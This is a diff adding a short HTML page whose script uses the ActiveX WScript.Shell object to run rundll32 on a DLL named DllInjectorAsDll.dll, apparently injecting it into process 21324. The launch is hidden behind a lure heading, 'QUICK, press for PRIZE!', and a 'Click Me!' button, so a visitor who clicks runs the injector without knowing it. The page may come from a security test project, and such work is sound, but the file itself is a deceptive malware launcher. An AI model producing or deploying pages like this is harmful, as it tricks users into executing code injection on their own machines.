@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html>
+<body>
+
+<script>
+function LaunchApp() {
+    var ws = new ActiveXObject("WScript.Shell");
+    ws.Exec("Rundll32.exe bin\DllInjectorAsDll.dll HelperFunc 21324");
+}
+</script>
+
+<h1>QUICK, press for PRIZE!</h1>
+
+<button type="button" onclick="LaunchApp()">Click Me!</button>
+ 
+</body>
+</html>
